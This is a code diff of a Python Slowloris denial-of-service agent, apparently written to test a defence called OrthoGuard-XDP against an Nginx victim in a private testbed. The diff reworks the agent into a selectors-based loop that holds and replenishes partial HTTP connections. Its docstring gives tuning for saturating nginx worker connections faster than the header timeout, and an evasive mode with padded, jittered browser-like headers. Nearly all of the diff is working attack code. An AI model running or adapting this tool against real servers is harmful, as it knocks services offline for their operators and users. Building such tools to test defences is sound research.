@@ -1,28 +1,26 @@
 #!/usr/bin/env python3
-"""Slowloris live-socket attack agent for OrthoGuard-XDP Phase 1.
+"""Slowloris agent for OrthoGuard-XDP (live sockets only, Rule 8).
 
-Rule 8: live sockets only, against a real Nginx victim. Each worker
-thread holds one connection open and trickles headers without ever
-sending the terminating blank line.
+Phase 3 rework: single-threaded selectors-based connection manager that
+CONTINUOUSLY MAINTAINS --conns active partial-HTTP connections,
+immediately replenishing any socket the server closes. Phase 2 measured
+that a thread-per-connection agent plateaued at nginx active~118
+(<128 worker_connections, excess accepted+closed/backlogged so the
+health probe always found a slot) and mass-expired at the ~12s
+client_header_timeout. Replenishment + keepalive cadence strictly
+faster than the header timeout (baseline 1.5-2.5s; evasive jittered
+0.8-4.5s, totals 250-850B padded lines) keeps worker slots saturated
+indefinitely for the session duration.
 
-- baseline: minimal initial line, then one tiny header every 2 s.
-- evasive: realistic browser-like initial header block padded to a
-  random 300-900 B first send, then jittered one-header-line sends
-  (random 150-700 B per line, uniform 0.3-3.5 s gaps).
-
-Phase 2 calibration: the default --conns is 145, deliberately above
-nginx worker_connections (128 in testbed/nginx_victim.conf) so the
-default connection count saturates the victim worker pool. Pass an
-explicit --conns to override (establishment/eviction helpers use
-smaller counts).
-
-SIGTERM/SIGINT sets a stop event; sockets are closed and exactly one
-JSON object is printed to stdout.
+Exactly one JSON object is printed to stdout. SIGTERM/SIGINT stops the
+loop gracefully (in-flight sockets are closed).
 """
 
 import argparse
+import errno
 import json
 import random
+import selectors
 import signal
 import socket
 import sys
@@ -37,76 +35,18 @@ def _signal_handler(signum, frame):
 
 
 def build_parser():
-    parser = argparse.ArgumentParser(description="Slowloris attack (live sockets)")
-    parser.add_argument("--mode", choices=["baseline", "evasive"], default="baseline")
+    parser = argparse.ArgumentParser(description="Slowloris (live sockets)")
+    parser.add_argument("--mode", choices=["baseline", "evasive"],
+                        default="baseline")
     parser.add_argument("--duration", type=float, default=20.0)
-    parser.add_argument("--conns", type=int, default=145,
-                        help="connections to hold open (default 145: >128 "
-                             "worker_connections, saturating the victim)")
+    parser.add_argument("--conns", type=int, default=160,
+                        help="target active partial connections to maintain")
     parser.add_argument("--target", default="10.10.2.2")
     parser.add_argument("--port", type=int, default=8080)
     parser.add_argument("--source-ip", default="10.10.1.2")
     parser.add_argument("--seed", type=int, default=42)
     parser.add_argument("--output", default=None)
     return parser
-
-
-class Counters:
-    def __init__(self):
-        self.lock = threading.Lock()
-        self.conns_opened = 0
-        self.conns_failed = 0
-        self.keepalives_sent = 0
-        self.bytes_sent = 0
-        self.send_errors = 0
-        self.open_sockets = set()
-
-    def note_opened(self, sock):
-        with self.lock:
-            self.conns_opened += 1
-            self.open_sockets.add(sock)
-
-    def note_failed(self):
-        with self.lock:
-            self.conns_failed += 1
-
-    def note_keepalive(self, nbytes):
-        with self.lock:
-            self.keepalives_sent += 1
-            self.bytes_sent += nbytes
-
-    def note_initial(self, nbytes):
-        with self.lock:
-            self.bytes_sent += nbytes
-
-    def note_send_error(self, sock):
-        with self.lock:
-            self.send_errors += 1
-            self.open_sockets.discard(sock)
-
-    def active_snapshot(self):
-        with self.lock:
-            return len(self.open_sockets)
-
-    def close_all(self):
-        with self.lock:
-            socks = list(self.open_sockets)
-            self.open_sockets.clear()
-        for sock in socks:
-            try:
-                sock.close()
-            except OSError:
-                pass
-
-    def snapshot(self):
-        with self.lock:
-            return {
-                "conns_opened": self.conns_opened,
-                "conns_failed": self.conns_failed,
-                "keepalives_sent": self.keepalives_sent,
-                "bytes_sent": self.bytes_sent,
-                "send_errors": self.send_errors,
-            }
 
 
 def evasive_initial_block(rng, target, port):
@@ -118,13 +58,9 @@ def evasive_initial_block(rng, target, port):
         "Accept-Language: en-US,en;q=0.9",
         "Connection: keep-alive",
     ]
-    # No terminating blank line: lines are joined with CRLF and the
-    # block ends with a single CRLF (end of last header line only).
-    total_target = rng.randint(300, 900)
+    total_target = rng.randint(250, 850)
     base = "\r\n".join(lines) + "\r\n"
     prefix = "X-Pad-0: "
-    # Bytes still needed so that base + pad line (incl. its CRLF) hits
-    # roughly total_target. Clamp to a minimum viable pad line.
     remaining = total_target - len(base) - 2
     pad_len = max(remaining - len(prefix), 1)
     block = base + prefix + ("x" * pad_len) + "\r\n"
@@ -133,109 +69,242 @@ def evasive_initial_block(rng, target, port):
 
 def evasive_keepalive_line(rng, idx):
     name = "X-Pad-%d" % idx
-    line_target = rng.randint(150, 700)
+    line_target = rng.randint(250, 850)
     prefix = name + ": "
     pad_len = max(line_target - len(prefix) - 2, 1)
     return (prefix + ("x" * pad_len) + "\r\n").encode("ascii")
 
 
-def worker(idx, args, counters, deadline):
-    rng = random.Random(args.seed * 100003 + idx)
-    sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-    try:
-        sock.setsockopt(socket.SOL_SOCKET, socket.SO_KEEPALIVE, 1)
-    except OSError:
-        pass
-    try:
-        sock.bind((args.source_ip, 0))
-        sock.settimeout(5.0)
-        sock.connect((args.target, args.port))
-    except OSError:
-        counters.note_failed()
-        try:
-            sock.close()
-        except OSError:
-            pass
-        return
+class Conn:
+    __slots__ = ("sock", "state", "out", "next_send", "tick", "opened")
 
-    counters.note_opened(sock)
-    try:
-        if args.mode == "baseline":
-            initial = b"GET / HTTP/1.1\r\n"
-            sock.sendall(initial)
-            counters.note_initial(len(initial))
-            tick = 0
-            while not STOP.is_set() and time.monotonic() < deadline:
-                if STOP.wait(2.0):
-                    break
-                if time.monotonic() >= deadline:
-                    break
-                payload = b"X-a: b\r\n"
-                sock.sendall(payload)
-                counters.note_keepalive(len(payload))
-                tick += 1
-        else:
-            initial = evasive_initial_block(rng, args.target, args.port)
-            sock.sendall(initial)
-            counters.note_initial(len(initial))
-            tick = 1
-            while not STOP.is_set() and time.monotonic() < deadline:
-                if STOP.wait(rng.uniform(0.3, 3.5)):
-                    break
-                if time.monotonic() >= deadline:
-                    break
-                payload = evasive_keepalive_line(rng, tick)
-                sock.sendall(payload)
-                counters.note_keepalive(len(payload))
-                tick += 1
-    except (OSError, socket.timeout):
-        counters.note_send_error(sock)
-    # Socket stays registered in open_sockets until main() snapshots
-    # active_at_end and closes everything; on send error it is removed.
+    def __init__(self, sock):
+        self.sock = sock
+        self.state = "connecting"  # or "open"
+        self.out = b""
+        self.next_send = 0.0
+        self.tick = 0
+        self.opened = False
 
 
 def main(argv=None):
     args = build_parser().parse_args(argv)
     signal.signal(signal.SIGTERM, _signal_handler)
     signal.signal(signal.SIGINT, _signal_handler)
-
+    rng = random.Random(args.seed)
+    sel = selectors.DefaultSelector()
+    conns = {}  # fileno -> Conn (connecting + open)
     start = time.monotonic()
     deadline = start + args.duration
-    counters = Counters()
-    threads = []
-    for idx in range(args.conns):
-        t = threading.Thread(target=worker, args=(idx, args, counters, deadline), daemon=True)
-        t.start()
-        threads.append(t)
 
-    # Wait until deadline or a stop signal, then join briefly.
-    while not STOP.is_set() and time.monotonic() < deadline:
-        STOP.wait(min(0.25, max(0.0, deadline - time.monotonic())))
-    STOP.set()
-    for t in threads:
-        t.join(timeout=6.0)
+    conns_opened = 0
+    conns_failed = 0
+    failed_attempts = 0
+    replacements = 0
+    reached_full = False
+    keepalives_sent = 0
+    bytes_sent = 0
+    send_errors = 0
 
-    active_at_end = counters.active_snapshot()
-    counters.close_all()
-    snap = counters.snapshot()
+    def new_attempt(now):
+        nonlocal failed_attempts
+        sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        try:
+            sock.setblocking(False)
+            sock.bind((args.source_ip, 0))
+            rc = sock.connect_ex((args.target, args.port))
+        except OSError:
+            failed_attempts += 1
+            try:
+                sock.close()
+            except OSError:
+                pass
+            return None
+        if rc not in (0, errno.EINPROGRESS, errno.EAGAIN, errno.EWOULDBLOCK):
+            failed_attempts += 1
+            try:
+                sock.close()
+            except OSError:
+                pass
+            return None
+        conn = Conn(sock)
+        conns[sock.fileno()] = conn
+        sel.register(sock, selectors.EVENT_WRITE, conn)
+        return conn
+
+    def drop(conn, was_opened):
+        nonlocal conns_failed
+        fd = conn.sock.fileno()
+        try:
+            sel.unregister(conn.sock)
+        except Exception:
+            pass
+        try:
+            conn.sock.close()
+        except OSError:
+            pass
+        conns.pop(fd, None)
+        if was_opened:
+            conns_failed += 1
+
+    def queue_send(conn, data):
+        nonlocal bytes_sent
+        conn.out += data
+        bytes_sent += len(data)
+
+    def on_connected(conn, now):
+        nonlocal conns_opened, replacements, reached_full
+        conn.state = "open"
+        conn.opened = True
+        conns_opened += 1
+        if reached_full:
+            replacements += 1
+        elif sum(1 for c in conns.values() if c.opened) >= args.conns:
+            reached_full = True
+        try:
+            sel.modify(conn.sock,
+                       selectors.EVENT_READ | selectors.EVENT_WRITE, conn)
+        except Exception:
+            pass
+        if args.mode == "baseline":
+            queue_send(conn, b"GET / HTTP/1.1\r\n")
+            conn.next_send = now + rng.uniform(1.5, 2.5)
+        else:
+            queue_send(conn, evasive_initial_block(rng, args.target, args.port))
+            conn.next_send = now + rng.uniform(0.8, 4.5)
+            conn.tick = 1
+
+    # Initial fill.
+    while len(conns) < args.conns and not STOP.is_set() and time.monotonic() < deadline:
+        if new_attempt(time.monotonic()) is None:
+            time.sleep(0.01)
+
+    while not STOP.is_set():
+        now = time.monotonic()
+        if now >= deadline:
+            break
+        # Replenish losses.
+        while len(conns) < args.conns and not STOP.is_set():
+            if new_attempt(now) is None:
+                break
+        # Next interesting time: earliest keepalive deadline.
+        timeout = 0.05
+        opened_conns = [c for c in conns.values() if c.opened]
+        if opened_conns:
+            nxt = min(c.next_send for c in opened_conns)
+            timeout = max(0.0, min(0.05, nxt - now))
+        events = sel.select(timeout)
+        now = time.monotonic()
+        for key, mask in events:
+            conn = key.data
+            if key.fd not in conns:
+                continue
+            if conn.state == "connecting":
+                if mask & selectors.EVENT_WRITE:
+                    err = conn.sock.getsockopt(
+                        socket.SOL_SOCKET, socket.SO_ERROR)
+                    if err != 0:
+                        drop(conn, was_opened=False)
+                        failed_attempts += 1
+                        continue
+                    on_connected(conn, now)
+                continue
+            # Open conn: peer close detection.
+            if mask & selectors.EVENT_READ:
+                try:
+                    peek = conn.sock.recv(4096, socket.MSG_PEEK)
+                except (ConnectionResetError, BrokenPipeError):
+                    peek = b""
+                except BlockingIOError:
+                    peek = None
+                except OSError:
+                    peek = b""
+                if peek == b"":
+                    drop(conn, was_opened=True)
+                    continue
+                # Unexpected payload (server spoke): drain and ignore.
+                if peek:
+                    try:
+                        conn.sock.recv(4096)
+                    except OSError:
+                        drop(conn, was_opened=True)
+                        continue
+            if mask & selectors.EVENT_WRITE and conn.out:
+                try:
+                    sent = conn.sock.send(conn.out)
+                    conn.out = conn.out[sent:]
+                except (BrokenPipeError, ConnectionResetError):
+                    send_errors += 1
+                    drop(conn, was_opened=True)
+                    continue
+                except BlockingIOError:
+                    pass
+                except OSError:
+                    send_errors += 1
+                    drop(conn, was_opened=True)
+                    continue
+        # Due keepalives + flush pending output on open conns.
+        now = time.monotonic()
+        for conn in list(conns.values()):
+            if conn.state != "open":
+                continue
+            if now >= conn.next_send:
+                if args.mode == "baseline":
+                    payload = b"X-a: b\r\n"
+                    interval = rng.uniform(1.5, 2.5)
+                else:
+                    payload = evasive_keepalive_line(rng, conn.tick)
+                    conn.tick += 1
+                    interval = rng.uniform(0.8, 4.5)
+                conn.out += payload
+                bytes_sent += len(payload)
+                keepalives_sent += 1
+                conn.next_send = now + interval
+            if conn.out:
+                try:
+                    sent = conn.sock.send(conn.out)
+                    conn.out = conn.out[sent:]
+                except (BrokenPipeError, ConnectionResetError):
+                    send_errors += 1
+                    drop(conn, was_opened=True)
+                except BlockingIOError:
+                    pass
+                except OSError:
+                    send_errors += 1
+                    drop(conn, was_opened=True)
+
+    active_at_end = sum(1 for c in conns.values() if c.opened)
+    for conn in list(conns.values()):
+        try:
+            sel.unregister(conn.sock)
+        except Exception:
+            pass
+        try:
+            conn.sock.close()
+        except OSError:
+            pass
+    conns.clear()
+    sel.close()
     result = {
         "mode": args.mode,
         "duration_s": time.monotonic() - start,
         "conns_requested": args.conns,
-        "conns_opened": snap["conns_opened"],
-        "conns_failed": snap["conns_failed"],
-        "keepalives_sent": snap["keepalives_sent"],
-        "bytes_sent": snap["bytes_sent"],
+        "conns_opened": conns_opened,
+        "conns_failed": conns_failed,
         "active_at_end": active_at_end,
-        "send_errors": snap["send_errors"],
+        "keepalives_sent": keepalives_sent,
+        "bytes_sent": bytes_sent,
+        "send_errors": send_errors,
+        "replacements": replacements,
+        "failed_attempts": failed_attempts,
     }
     if args.output:
         try:
             with open(args.output, "w", encoding="utf-8") as fh:
-                json.dump(result, fh, sort_keys=True)
-                fh.write("\n")
+                fh.write(json.dumps(result, sort_keys=True) + "\n")
         except OSError as exc:
-            print("attack_slowloris: cannot write --output: %s" % exc, file=sys.stderr)
+            print("attack_slowloris: cannot write --output: %s" % exc,
+                  file=sys.stderr)
     print(json.dumps(result, sort_keys=True), flush=True)
     return 0
 
